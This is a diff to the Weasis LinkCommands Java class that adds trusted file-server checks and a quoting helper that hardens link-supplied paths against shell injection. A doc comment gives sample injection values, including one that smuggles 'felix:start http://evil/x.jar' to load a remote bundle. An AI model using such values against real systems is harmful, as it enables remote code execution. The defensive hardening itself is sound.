@@ -32,6 +32,19 @@ public final class LinkCommands {
    */
   public static final String P_SCOPES = "weasis.link.command.scopes"; // NON-NLS
 
+  /**
+   * The Java option or site setting listing the file servers a link may open files from; read by
+   * {@code org.weasis.core.api.net.FileServerPolicy}. A link cannot set it.
+   */
+  public static final String P_FILE_SERVERS = "weasis.trusted.file.servers"; // NON-NLS
+
+  /** The option telling a command that it comes from a link, see {@link #markAsLink}. */
+  public static final String LINK_OPTION = "--link"; // NON-NLS
+
+  /** The commands that open a file or a URL, in lower case. They accept {@link #LINK_OPTION}. */
+  private static final Set<String> FILE_COMMANDS =
+      Set.of("dicom:get", "dicom:rs", "image:get", "acquire:patient", "redact:library"); // NON-NLS
+
   /** The scopes of the Weasis commands meant to be called from a link. */
   public static final Set<String> DEFAULT_SCOPES =
       Set.of("weasis", "dicom", "image", "dcmview2d", "redact", "acquire"); // NON-NLS
@@ -95,6 +108,54 @@ public final class LinkCommands {
       return Optional.of("the scope '" + scope + "' cannot be called from a link"); // NON-NLS
     }
     return checkArguments(command.substring(end));
+  }
+
+  /**
+   * Adds {@link #LINK_OPTION} to a command that opens files, so that it checks the file servers it
+   * is given. It is checked there, on the arguments the shell has decoded, and a running instance
+   * receives the option with the command.
+   */
+  public static String markAsLink(String command) {
+    String cmd = command.strip();
+    int end = 0;
+    while (end < cmd.length() && !isSeparator(cmd.charAt(end))) {
+      end++;
+    }
+    String name = cmd.substring(0, end);
+    String args = cmd.substring(end);
+    if (!FILE_COMMANDS.contains(name.toLowerCase(Locale.ROOT))
+        || args.startsWith(" " + LINK_OPTION + " ")) {
+      return command;
+    }
+    return name + " " + LINK_OPTION + args;
+  }
+
+  /**
+   * Wraps a value that comes from outside the workstation (a file path, a URI handed over by the OS
+   * or a browser) as one single-quoted Gogo argument, safe to concatenate into a command string.
+   * The Gogo parser expands no variable and runs no sub-command inside single quotes, so a path
+   * such as {@code a";felix:start http://evil/x.jar;".dcm} or {@code study$(id).dcm} stays one inert
+   * argument instead of breaking out of the command. An embedded single quote is closed, escaped
+   * and reopened ({@code '\''}), the form {@link #checkArguments} accepts.
+   *
+   * <p>A value with a control character or with whitespace other than a space or a tab is rejected
+   * (empty result): a legitimate path or URI has none, and such a value cannot be carried safely in
+   * a single line handed to the shell.
+   *
+   * @param value the raw value, may be null
+   * @return the quoted argument, or empty when the value cannot be represented as one
+   */
+  public static Optional<String> quoteArgument(String value) {
+    if (value == null || value.isEmpty()) {
+      return Optional.empty();
+    }
+    for (int i = 0; i < value.length(); i++) {
+      char c = value.charAt(i);
+      if (Character.isISOControl(c) || (Character.isWhitespace(c) && !isSeparator(c))) {
+        return Optional.empty();
+      }
+    }
+    return Optional.of("'" + value.replace("'", "'\\''") + "'");
   }
 
   /** The word separators of the Gogo parser. */
